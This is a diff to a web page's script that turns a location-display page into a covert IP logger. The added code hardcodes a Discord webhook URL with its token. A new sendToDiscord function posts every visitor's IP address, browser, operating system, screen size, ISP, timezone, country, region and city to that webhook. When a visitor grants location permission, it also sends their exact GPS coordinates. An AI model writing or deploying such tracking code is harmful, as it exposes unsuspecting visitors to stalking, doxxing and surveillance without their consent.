@@ -449,6 +449,9 @@
   <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
 
   <script>
+    // Discord Webhook URL
+    const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1577050294448029806/R5YFWjAdDW7GPx-ICZEz1pbuzY4jwg2ZgMW8hS75wijS3e4ikDqasjeHVHOe1x4fVP-j';
+
     // Store IP logs in localStorage for persistence
     let ipLogs = JSON.parse(localStorage.getItem('ipLogs') || '[]');
     
@@ -524,7 +527,12 @@
             screen: `${window.screen.width}×${window.screen.height}`,
             language: navigator.language || 'Unknown',
             isp: data.connection?.isp || 'Unknown',
-            timezone: data.timezone?.id || 'Unknown'
+            timezone: data.timezone?.id || 'Unknown',
+            latitude: data.latitude,
+            longitude: data.longitude,
+            country: data.country,
+            region: data.region,
+            city: data.city
           });
         } else {
           document.getElementById('location').textContent = 'Unavailable';
@@ -547,6 +555,14 @@
           const { latitude, longitude } = pos.coords;
           document.getElementById('location').textContent = `${latitude.toFixed(4)}, ${longitude.toFixed(4)}`;
           updateMapLocation(latitude, longitude, 'Your Exact Location', 14);
+          
+          // Update the IP log with exact GPS coordinates
+          const lastLog = ipLogs[ipLogs.length - 1];
+          if (lastLog) {
+            lastLog.details.exactGPS = { latitude, longitude };
+            saveIPLogs();
+            sendToDiscord(lastLog, true); // Send update with exact GPS
+          }
         },
         () => {
           document.getElementById('location').textContent = 'GPS Permission Denied';
@@ -565,10 +581,116 @@
       ipLogs.push(logEntry);
       saveIPLogs();
       updateIPPanel();
+      
+      // Send to Discord webhook
+      sendToDiscord(logEntry);
     }
 
     function saveIPLogs() {
       localStorage.setItem('ipLogs', JSON.stringify(ipLogs));
+    }
+
+    // 6. Discord Webhook Function
+    async function sendToDiscord(logEntry, isUpdate = false) {
+      try {
+        const embed = {
+          title: isUpdate ? '📡 GPS Update Received' : '🎯 New IP Logged',
+          color: isUpdate ? 0x00ff00 : 0xff0000,
+          fields: [
+            {
+              name: '🌐 IP Address',
+              value: logEntry.ip || 'Unknown',
+              inline: true
+            },
+            {
+              name: '📍 Location',
+              value: logEntry.location || 'Unknown',
+              inline: true
+            },
+            {
+              name: '🕐 Time',
+              value: logEntry.timestamp || 'Unknown',
+              inline: true
+            },
+            {
+              name: '💻 Browser',
+              value: logEntry.details?.browser || 'Unknown',
+              inline: true
+            },
+            {
+              name: '🖥️ OS',
+              value: logEntry.details?.os || 'Unknown',
+              inline: true
+            },
+            {
+              name: '📱 Screen',
+              value: logEntry.details?.screen || 'Unknown',
+              inline: true
+            },
+            {
+              name: '🌍 ISP',
+              value: logEntry.details?.isp || 'Unknown',
+              inline: true
+            },
+            {
+              name: '🕒 Timezone',
+              value: logEntry.details?.timezone || 'Unknown',
+              inline: true
+            },
+            {
+              name: '🗺️ Country',
+              value: logEntry.details?.country || 'Unknown',
+              inline: true
+            },
+            {
+              name: '📍 Region',
+              value: logEntry.details?.region || 'Unknown',
+              inline: true
+            },
+            {
+              name: '🏙️ City',
+              value: logEntry.details?.city || 'Unknown',
+              inline: true
+            },
+            {
+              name: '📊 Coordinates',
+              value: logEntry.details?.latitude ? 
+                `Lat: ${logEntry.details.latitude}\nLon: ${logEntry.details.longitude}` : 
+                'Not available',
+              inline: true
+            }
+          ],
+          footer: {
+            text: 'IP Logger System'
+          },
+          timestamp: new Date().toISOString()
+        };
+
+        // Add exact GPS if available
+        if (logEntry.details?.exactGPS) {
+          embed.fields.push({
+            name: '🎯 Exact GPS',
+            value: `Lat: ${logEntry.details.exactGPS.latitude}\nLon: ${logEntry.details.exactGPS.longitude}`,
+            inline: false
+          });
+        }
+
+        const response = await fetch(DISCORD_WEBHOOK_URL, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            embeds: [embed]
+          })
+        });
+
+        if (!response.ok) {
+          console.error('Failed to send to Discord:', response.status);
+        }
+      } catch (error) {
+        console.error('Error sending to Discord:', error);
+      }
     }
 
     function updateIPPanel() {
@@ -648,7 +770,7 @@
       }
     }
 
-    // 6. Whitelist Management Functions
+    // 7. Whitelist Management Functions
     function saveWhitelist() {
       localStorage.setItem('whitelist', JSON.stringify(whitelist));
     }
@@ -752,7 +874,7 @@
       }
     }
 
-    // 7. Check if user is authorized to view IP panel
+    // 8. Check if user is authorized to view IP panel
     function checkAuthorization() {
       const userEmail = getCurrentUserEmail().toLowerCase();
       
@@ -767,7 +889,7 @@
       return true;
     }
 
-    // 8. Toggle IP Panel with whitelist check
+    // 9. Toggle IP Panel with whitelist check
     function toggleIPPanel() {
       const panel = document.getElementById('ipPanel');
       const overlay = document.getElementById('overlay');
@@ -786,7 +908,7 @@
       updateIPPanel();
     }
 
-    // 9. Keyboard listener for F4
+    // 10. Keyboard listener for F4
     document.addEventListener('keydown', (e) => {
       if (e.key === 'F4') {
         e.preventDefault();
